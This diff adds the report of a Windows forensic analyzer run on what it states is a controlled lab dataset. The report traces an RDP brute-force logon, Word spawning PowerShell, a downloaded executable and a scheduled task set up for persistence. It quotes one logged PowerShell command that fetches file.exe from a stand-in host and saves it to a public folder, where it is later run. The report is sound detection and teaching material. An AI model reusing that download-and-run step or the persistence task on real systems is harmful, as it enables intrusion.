@@ -1,0 +1,70 @@
+======================================================================
+WINDOWS FORENSIC ANALYZER
+======================================================================
+
+Total events: 17
+
+EVENT ID COUNTS
+4688: 6
+4625: 5
+4624: 4
+4104: 1
+4698: 1
+
+SUCCESSFUL LOGONS
+2026-09-06 19:00:01 | Account=MHMD | LogonType=2 | SourceIP=LOCAL
+2026-09-06 19:10:31 | Account=administrator | LogonType=10 | SourceIP=203.0.113.50
+2026-09-06 19:20:03 | Account=backupsvc | LogonType=3 | SourceIP=192.168.1.20
+2026-09-06 19:30:05 | Account=MHMD | LogonType=2 | SourceIP=LOCAL
+
+FAILED LOGONS
+2026-09-06 19:10:02 | Account=administrator | LogonType=10 | SourceIP=203.0.113.50
+2026-09-06 19:10:08 | Account=administrator | LogonType=10 | SourceIP=203.0.113.50
+2026-09-06 19:10:13 | Account=administrator | LogonType=10 | SourceIP=203.0.113.50
+2026-09-06 19:10:18 | Account=administrator | LogonType=10 | SourceIP=203.0.113.50
+2026-09-06 19:10:24 | Account=administrator | LogonType=10 | SourceIP=203.0.113.50
+
+SUSPICIOUS RDP ACTIVITY
+203.0.113.50: Possible RDP brute-force activity against administrator (5 failed logons)
+203.0.113.50: Successful RDP logon followed the failures at 2026-09-06 19:10:31
+
+PROCESS CREATION ACTIVITY
+2026-09-06 19:03:14 | Account=MHMD | Parent=explorer.exe | Process=chrome.exe
+2026-09-06 19:05:27 | Account=MHMD | Parent=explorer.exe | Process=notepad.exe
+2026-09-06 19:11:02 | Account=administrator | Parent=explorer.exe | Process=WINWORD.EXE
+2026-09-06 19:11:18 | Account=administrator | Parent=WINWORD.EXE | Process=powershell.exe
+2026-09-06 19:11:29 | Account=administrator | Parent=powershell.exe | Process=C:\Users\Public\file.exe
+2026-09-06 19:21:44 | Account=backupsvc | Parent=services.exe | Process=backup.exe
+
+SUSPICIOUS PROCESS CHAIN
+2026-09-06 19:11:18: WINWORD.EXE launched powershell.exe
+2026-09-06 19:11:29: powershell.exe launched C:\Users\Public\file.exe
+
+POWERSHELL SCRIPT BLOCK ACTIVITY
+2026-09-06 19:11:20 | Account=administrator
+Raw event: 2026-09-06 19:11:20 EventID=4104 Account=administrator ScriptBlock="Invoke-WebRequest http://example.test/file.exe -OutFile C:\Users\Public\file.exe"
+
+SCHEDULED TASK / PERSISTENCE ACTIVITY
+2026-09-06 19:12:07 | Account=administrator | Task=WindowsUpdateCheck | Program=C:\Users\Public\file.exe | Trigger=AtLogon
+Possible persistence: scheduled task is configured to run the suspicious file at user logon.
+
+FORENSIC TIMELINE — ADMINISTRATOR
+2026-09-06 19:10:02 EventID=4625 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:10:08 EventID=4625 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:10:13 EventID=4625 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:10:18 EventID=4625 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:10:24 EventID=4625 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:10:31 EventID=4624 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:11:02 EventID=4688 Account=administrator Parent=explorer.exe Process=WINWORD.EXE
+2026-09-06 19:11:18 EventID=4688 Account=administrator Parent=WINWORD.EXE Process=powershell.exe
+2026-09-06 19:11:20 EventID=4104 Account=administrator ScriptBlock="Invoke-WebRequest http://example.test/file.exe -OutFile C:\Users\Public\file.exe"
+2026-09-06 19:11:29 EventID=4688 Account=administrator Parent=powershell.exe Process=C:\Users\Public\file.exe
+2026-09-06 19:12:07 EventID=4698 Account=administrator TaskName=WindowsUpdateCheck Program=C:\Users\Public\file.exe Trigger=AtLogon
+
+ANALYST SUMMARY
+- 203.0.113.50 generated five failed RDP logons against administrator followed by a successful RDP logon.
+- WINWORD.EXE later launched powershell.exe under the administrator account.
+- PowerShell executed a script block that downloaded file.exe to C:\Users\Public\file.exe.
+- PowerShell then launched the downloaded file.
+- A scheduled task named WindowsUpdateCheck was created to run the same file at logon, indicating possible persistence.
+- These findings are from a controlled lab dataset and do not represent a real compromise.
